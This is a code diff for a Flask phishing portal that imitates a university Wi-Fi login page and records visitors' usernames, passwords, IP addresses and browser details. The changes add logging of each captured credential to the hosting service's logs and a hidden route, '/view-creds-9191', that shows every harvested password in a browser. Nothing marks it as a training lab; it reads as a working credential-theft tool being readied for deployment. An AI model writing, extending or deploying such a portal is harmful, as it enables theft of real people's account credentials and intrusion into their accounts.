@@ -6,6 +6,9 @@ app = Flask(__name__)
 LOG_FILE = os.path.join(os.path.dirname(__file__), "captured_creds.txt")
 LOGO_FILE = os.path.join(os.path.dirname(__file__), "logo.png")
 
+# Optional secret token for viewing creds in browser
+ADMIN_TOKEN = "9191"
+
 PORTAL_HTML = """
 <!DOCTYPE html>
 <html lang="en">
@@ -47,7 +50,6 @@ PORTAL_HTML = """
     height: 115px;
     object-fit: contain;
   }
-  /* Fallback SVG logo if logo.png is missing */
   .logo-fallback {
     width: 110px; height: 110px;
     border-radius: 50%;
@@ -145,7 +147,6 @@ PORTAL_HTML = """
       {% if has_logo %}
         <img src="/logo.png" alt="University Logo">
       {% else %}
-        <!-- Fallback stylized circle logo -->
         <div class="logo-fallback">
           <svg width="90" height="90" viewBox="0 0 100 100">
             <circle cx="50" cy="50" r="44" fill="none" stroke="#e0e0e0" stroke-width="6"/>
@@ -194,7 +195,7 @@ CONNECTED_HTML = """
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Connected</title>
+<title>You're in</title>
 <style>
   body {
     margin: 0; font-family: Arial, Helvetica, sans-serif;
@@ -220,7 +221,7 @@ CONNECTED_HTML = """
 <body>
   <div class="box">
     <div class="check">✓</div>
-    <h2>You are connected</h2>
+    <h2>You're in</h2>
     <p>You can now browse the internet safely.</p>
   </div>
 </body>
@@ -255,10 +256,31 @@ def login():
     ua = request.headers.get('User-Agent', '')
     ts = datetime.datetime.now().strftime('%Y-%m-%d %H:%M:%S')
 
-    with open(LOG_FILE, 'a', encoding='utf-8') as f:
-        f.write(f"[{ts}] IP={ip} USER={username} PASS={password} UA={ua}\n")
+    entry = f"[{ts}] IP={ip} USER={username} PASS={password} UA={ua}"
+
+    # 1. Print to Render logs (Option 1)
+    print(f"CAPTURED -> {entry}", flush=True)
+
+    # 2. Save to file
+    try:
+        with open(LOG_FILE, 'a', encoding='utf-8') as f:
+            f.write(entry + "\n")
+    except Exception as e:
+        print(f"File log error: {e}", flush=True)
 
     return render_template_string(CONNECTED_HTML)
+
+# Secret admin viewer: /view-creds-9191
+@app.route('/view-creds-' + ADMIN_TOKEN)
+def view_creds():
+    if os.path.exists(LOG_FILE):
+        with open(LOG_FILE, 'r', encoding='utf-8') as f:
+            content = f.read()
+        if not content.strip():
+            content = "No credentials captured yet."
+    else:
+        content = "No credentials captured yet."
+    return f"<html><body style='font-family:monospace;padding:20px;'><h2>Captured Credentials</h2><pre>{content}</pre></body></html>"
 
 @app.route('/forgot')
 @app.route('/email')
@@ -266,5 +288,4 @@ def dummy_links():
     return redirect('/portal.html')
 
 if __name__ == '__main__':
-    # Use port 80 if running as Admin, otherwise 8080
     app.run(host='0.0.0.0', port=8080, debug=False)
